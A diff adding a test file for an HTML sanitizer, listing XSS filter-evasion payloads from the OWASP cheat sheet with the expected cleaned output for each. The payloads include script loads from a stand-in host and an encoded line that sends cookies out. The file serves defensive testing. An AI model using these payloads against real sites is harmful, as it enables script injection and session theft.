@@ -1,0 +1,197 @@
+// Vectors from the OWASP XSS Filter Evasion Cheat Sheet by the OWASP Cheat Sheet Series Team, first
+// written by RSnake (Robert Hansen):
+// https://cheatsheetseries.owasp.org/cheatsheets/XSS_Filter_Evasion_Cheat_Sheet.html
+// Changed: no-break spaces that its source has in place of spaces are spaces here. The expected
+// results are this package's own. Unlike the rest of the package, this file is under the cheat
+// sheet's licence, CC BY-SA 4.0: https://creativecommons.org/licenses/by-sa/4.0/
+namespace html_sanitizer
+
+priv const OWASP: [(str, str); 96] = [
+    ("<SCRIPT SRC=https://example.com/xss-test.js></SCRIPT>", ""),
+    (
+        "javascript:/*--></title></style></textarea></script></xmp>\n<svg/onload='+/\"`/+/onmouseover=1/+/[*/[]/+alert(42);//'>",
+        "javascript:/*--&gt;\n",
+    ),
+    ("\\<a onmouseover=\"alert(document.cookie)\"\\>xxs link\\</a\\>", "\\<a>xxs link\\</a>"),
+    ("\\<a onmouseover=alert(document.cookie)\\>xxs link\\</a\\>", "\\<a>xxs link\\</a>"),
+    ("<IMG \"\"\"><SCRIPT>alert(\"XSS\")</SCRIPT>\"\\>", "<img>&quot;\\&gt;"),
+    (
+        "<a href=\"javascript:alert(String.fromCharCode(88,83,83))\">Click Me!</a>",
+        "<a>Click Me!</a>",
+    ),
+    ("<IMG SRC=# onmouseover=\"alert('xxs')\">", "<img src=\"#\">"),
+    (
+        "<IMG SRC= onmouseover=\"alert('xxs')\">",
+        "<img src=\"onmouseover=&quot;alert(&#39;xxs&#39;)&quot;\">",
+    ),
+    ("<IMG onmouseover=\"alert('xxs')\">", "<img>"),
+    ("<IMG SRC=/ onerror=\"alert(String.fromCharCode(88,83,83))\"></img>", "<img src=\"/\">"),
+    (
+        "<img src=x onerror=\"&#0000106&#0000097&#0000118&#0000097&#0000115&#0000099&#0000114&#0000105&#0000112&#0000116&#0000058&#0000097&#0000108&#0000101&#0000114&#0000116&#0000040&#0000039&#0000088&#0000083&#0000083&#0000039&#0000041\">",
+        "<img src=\"x\">",
+    ),
+    (
+        "<a href=\"&#106;&#97;&#118;&#97;&#115;&#99;&#114;&#105;&#112;&#116;&#58;&#97;&#108;&#101;&#114;&#116;&#40;&#39;&#88;&#83;&#83;&#39;&#41;\">Click Me!</a>",
+        "<a>Click Me!</a>",
+    ),
+    (
+        "<a href=\"&#0000106&#0000097&#0000118&#0000097&#0000115&#0000099&#0000114&#0000105&#0000112&#0000116&#0000058&#0000097&#0000108&#0000101&#0000114&#0000116&#0000040&#0000039&#0000088&#0000083&#0000083&#0000039&#0000041\">Click Me</a>",
+        "<a>Click Me</a>",
+    ),
+    (
+        "<a href=\"&#x6A&#x61&#x76&#x61&#x73&#x63&#x72&#x69&#x70&#x74&#x3A&#x61&#x6C&#x65&#x72&#x74&#x28&#x27&#x58&#x53&#x53&#x27&#x29\">Click Me</a>",
+        "<a>Click Me</a>",
+    ),
+    ("<a href=\"jav\tascript:alert('XSS');\">Click Me</a>", "<a>Click Me</a>"),
+    ("<a href=\"jav&#x09;ascript:alert('XSS');\">Click Me</a>", "<a>Click Me</a>"),
+    ("<a href=\"jav&#x0A;ascript:alert('XSS');\">Click Me</a>", "<a>Click Me</a>"),
+    ("<a href=\"jav&#x0D;ascript:alert('XSS');\">Click Me</a>", "<a>Click Me</a>"),
+    ("<a href=\" &#14;  javascript:alert('XSS');\">Click Me</a>", "<a>Click Me</a>"),
+    ("<SCRIPT/XSS SRC=\"http://xss.rocks/xss.js\"></SCRIPT>", ""),
+    ("<BODY onload!#$$%&()*~+-_.,:;?@[/|\\]^`=alert(\"XSS\")>", ""),
+    ("<SCRIPT/SRC=\"http://xss.rocks/xss.js\"></SCRIPT>", ""),
+    ("<<SCRIPT>alert(\"XSS\");//\\<</SCRIPT>", "&lt;"),
+    ("<SCRIPT SRC=http://xss.rocks/xss.js?< B >", ""),
+    ("<SCRIPT SRC=//xss.rocks/.j>", ""),
+    ("</script><script>alert('XSS');</script>", ""),
+    ("</TITLE><SCRIPT>alert(\"XSS\");</SCRIPT>", ""),
+    ("<INPUT TYPE=\"IMAGE\" SRC=\"javascript:alert('XSS');\">", ""),
+    ("<BODY BACKGROUND=\"javascript:alert('XSS')\">", ""),
+    ("<IMG LOWSRC=\"javascript:alert('XSS')\">", "<img>"),
+    ("<svg/onload=alert('XSS')>", ""),
+    ("<BODY ONLOAD=alert('XSS')>", ""),
+    ("<BGSOUND SRC=\"javascript:alert('XSS');\">", ""),
+    ("<BR SIZE=\"&{alert('XSS')}\">", "<br>"),
+    ("<LINK REL=\"stylesheet\" HREF=\"javascript:alert('XSS');\">", ""),
+    ("<LINK REL=\"stylesheet\" HREF=\"http://xss.rocks/xss.css\">", ""),
+    ("<STYLE>@import'http://xss.rocks/xss.css';</STYLE>", ""),
+    (
+        "<STYLE>.XSS{background-image:url(\"javascript:alert('XSS')\");}</STYLE><A CLASS=XSS></A>",
+        "<a></a>",
+    ),
+    (
+        "<STYLE type=\"text/css\">BODY{background:url(\"javascript:alert('XSS')\")}</STYLE>\n<STYLE type=\"text/css\">BODY{background:url(\"<javascript:alert>('XSS')\")}</STYLE>",
+        "\n",
+    ),
+    ("<META HTTP-EQUIV=\"refresh\" CONTENT=\"0;url=javascript:alert('XSS');\">", ""),
+    (
+        "<META HTTP-EQUIV=\"refresh\" CONTENT=\"0;url=data:text/html base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4K\">",
+        "",
+    ),
+    ("<META HTTP-EQUIV=\"refresh\" CONTENT=\"0; URL=http://;URL=javascript:alert('XSS');\">", ""),
+    ("<IFRAME SRC=\"javascript:alert('XSS');\"></IFRAME>", ""),
+    ("<IFRAME SRC=# onmouseover=\"alert(document.cookie)\"></IFRAME>", ""),
+    ("<FRAMESET><FRAME SRC=\"javascript:alert('XSS');\"></FRAMESET>", ""),
+    ("<TABLE BACKGROUND=\"javascript:alert('XSS')\">", "<table></table>"),
+    ("<TABLE><TD BACKGROUND=\"javascript:alert('XSS')\">", "<table><td></td></table>"),
+    ("<DIV STYLE=\"background-image: url(javascript:alert('XSS'))\">", "<div></div>"),
+    (
+        "<DIV STYLE=\"background-image:\\0075\\0072\\006C\\0028'\\006a\\0061\\0076\\0061\\0073\\0063\\0072\\0069\\0070\\0074\\003a\\0061\\006c\\0065\\0072\\0074\\0028.1027\\0058.1053\\0053\\0027\\0029'\\0029\">",
+        "<div></div>",
+    ),
+    ("<OBJECT TYPE=\"text/x-scriptlet\" DATA=\"http://xss.rocks/scriptlet.html\"></OBJECT>", ""),
+    (
+        "<EMBED SRC=\"data:image/svg+xml;base64,PHN2ZyB4bWxuczpzdmc9Imh0dH A6Ly93d3cudzMub3JnLzIwMDAvc3ZnIiB4bWxucz0iaHR0cDovL3d3dy53My5vcmcv MjAwMC9zdmciIHhtbG5zOnhsaW5rPSJodHRwOi8vd3d3LnczLm9yZy8xOTk5L3hs aW5rIiB2ZXJzaW9uPSIxLjAiIHg9IjAiIHk9IjAiIHdpZHRoPSIxOTQiIGhlaWdodD0iMjAw IiBpZD0ieHNzIj48c2NyaXB0IHR5cGU9InRleHQvZWNtYXNjcmlwdCI+YWxlcnQoIlh TUyIpOzwvc2NyaXB0Pjwvc3ZnPg==\" type=\"image/svg+xml\" AllowScriptAccess=\"always\"></EMBED>",
+        "",
+    ),
+    ("<SCRIPT SRC=\"http://xss.rocks/xss.jpg\"></SCRIPT>", ""),
+    ("<SCRIPT a=\">\" SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>", ""),
+    ("<SCRIPT =\">\" SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>", ""),
+    ("<SCRIPT a=\">\" '' SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>", ""),
+    ("<SCRIPT \"a='>'\" SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>", ""),
+    ("<SCRIPT a=`>` SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>", ""),
+    ("<SCRIPT a=\">'>\" SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>", ""),
+    (
+        "<SCRIPT>document.write(\"<SCRI\");</SCRIPT>PT SRC=\"httx://xss.rocks/xss.js\"></SCRIPT>",
+        "PT SRC=&quot;httx://xss.rocks/xss.js&quot;&gt;",
+    ),
+    (
+        "<A HREF=\"http://66.102.7.147/\">XSS</A>",
+        "<a href=\"http://66.102.7.147/\" rel=\"noopener noreferrer nofollow\">XSS</a>",
+    ),
+    (
+        "<A HREF=\"http://%77%77%77%2E%67%6F%6F%67%6C%65%2E%63%6F%6D\">XSS</A>",
+        "<a href=\"http://%77%77%77%2E%67%6F%6F%67%6C%65%2E%63%6F%6D\" rel=\"noopener noreferrer nofollow\">XSS</a>",
+    ),
+    (
+        "<A HREF=\"http://1113982867/\">XSS</A>",
+        "<a href=\"http://1113982867/\" rel=\"noopener noreferrer nofollow\">XSS</a>",
+    ),
+    (
+        "<A HREF=\"http://0x42.0x0000066.0x7.0x93/\">XSS</A>",
+        "<a href=\"http://0x42.0x0000066.0x7.0x93/\" rel=\"noopener noreferrer nofollow\">XSS</a>",
+    ),
+    (
+        "<A HREF=\"http://0102.0146.0007.00000223/\">XSS</A>",
+        "<a href=\"http://0102.0146.0007.00000223/\" rel=\"noopener noreferrer nofollow\">XSS</a>",
+    ),
+    (
+        "<img onload=\"eval(atob('ZG9jdW1lbnQubG9jYXRpb249Imh0dHA6Ly9saXN0ZXJuSVAvIitkb2N1bWVudC5jb29raWU='))\">",
+        "<img>",
+    ),
+    ("<A HREF=\"h\ntt  p://6\t6.000146.0x7.147/\">XSS</A>", "<a>XSS</a>"),
+    (
+        "<A HREF=\"//www.google.com/\">XSS</A>",
+        "<a href=\"//www.google.com/\" rel=\"noopener noreferrer nofollow\">XSS</a>",
+    ),
+    (
+        "<A HREF=\"http://google.com/\">XSS</A>",
+        "<a href=\"http://google.com/\" rel=\"noopener noreferrer nofollow\">XSS</a>",
+    ),
+    (
+        "<A HREF=\"http://www.google.com./\">XSS</A>",
+        "<a href=\"http://www.google.com./\" rel=\"noopener noreferrer nofollow\">XSS</a>",
+    ),
+    ("<A HREF=\"javascript:document.location='http://www.google.com/'\">XSS</A>", "<a>XSS</a>"),
+    (
+        "<A HREF=\"http://www.google.com/ogle.com/\">XSS</A>",
+        "<a href=\"http://www.google.com/ogle.com/\" rel=\"noopener noreferrer nofollow\">XSS</a>",
+    ),
+    (
+        "<a href=\"/share?content_type=1&title=This is a regular title&amp;content_type=1;alert(1)\">Share</a>",
+        "<a href=\"/share?content_type=1&amp;title=This is a regular title&amp;content_type=1;alert(1)\" rel=\"noopener noreferrer nofollow\">Share</a>",
+    ),
+    ("<IMG SRC=\"`<javascript:alert>`('XSS')\"", ""),
+    ("<IMG DYNSRC=\"javascript:alert('XSS')\">", "<img>"),
+    (
+        "<STYLE>li {list-style-image: url(\"javascript:alert('XSS')\");}</STYLE><UL><LI>XSS</br>",
+        "<ul><li>XSS<br></li></ul>",
+    ),
+    ("<IMG SRC='vbscript:msgbox(\"XSS\")'>", "<img>"),
+    ("<STYLE>@im\\port'\\ja\\vasc\\ript:alert(\"XSS\")';</STYLE>", ""),
+    ("<IMG STYLE=\"xss:expr/*XSS*/ession(alert('XSS'))\">", "<img>"),
+    (
+        "exp/*<A STYLE='no\\xss:noxss(\"*//*\");\nxss:ex/*XSS*//*/*/pression(alert(\"XSS\"))'>",
+        "exp/*<a></a>",
+    ),
+    ("<XSS STYLE=\"xss:expression(alert('XSS'))\">", ""),
+    ("<XSS STYLE=\"behavior: url(xss.htc);\">", ""),
+    ("<DIV STYLE=\"background-image: url(\u{1}javascript:alert('XSS'))\">", "<div></div>"),
+    ("<DIV STYLE=\"width: expression(alert('XSS'));\">", "<div></div>"),
+    ("<!--[if gte IE 4]>\n<SCRIPT>alert('XSS');</SCRIPT>\n<![endif]-->", ""),
+    ("<BASE HREF=\"javascript:alert('XSS');//\">", ""),
+    (
+        "<XML ID=\"xss\"><I><B><IMG SRC=\"javas<!-- -->cript:alert('XSS')\"></B></I></XML>\n<SPAN DATASRC=\"#xss\" DATAFLD=\"B\" DATAFORMATAS=\"HTML\"></SPAN>",
+        "<i><b><img></b></i>\n<span></span>",
+    ),
+    (
+        "<XML SRC=\"xsstest.xml\" ID=I></XML>\n<SPAN DATASRC=#I DATAFLD=C DATAFORMATAS=HTML></SPAN>",
+        "\n<span></span>",
+    ),
+    (
+        "<HTML><BODY>\n<?xml:namespace prefix=\"t\" ns=\"urn:schemas-microsoft-com:time\">\n<?import namespace=\"t\" implementation=\"#default#time2\">\n<t:set attributeName=\"innerHTML\" to=\"XSS<SCRIPT DEFER>alert(\"XSS\")</SCRIPT>\">\n</BODY></HTML>",
+        "\n\n\n&quot;&gt;\n",
+    ),
+    ("<STYLE>BODY{-moz-binding:url(\"http://xss.rocks/xssmoz.xml#xss\")}</STYLE>", ""),
+    ("<script> ... setTimeout(\\\\\"writetitle()\\\\\",$$\\_GET\\[xss\\]) ... </script>", ""),
+    ("<script> ... eval($$\\_GET\\[xss\\]); ... </script>", ""),
+    ("/?param=<javascript:alert(document.cookie>)", "/?param=)"),
+    ("/?param=<data:text/html;base64,PHNjcmlwdD5hbGVydCgnWFNTJyk8L3NjcmlwdD4=", "/?param="),
+    ("<svg><script xlink:href=data&colon;,window.open('https://www.google.com/')></script", ""),
+    ("<script x> alert(1) </script 1=2", ""),
+    ("<IMG SRC=java\u{0}script:alert(\"XSS\")>", "<img>"),
+]
+
+test "OWASP's filter evasion vectors" {
+    for (input, want) in OWASP { std.test.assert_eq_str(input, clean(input), want) }
+}
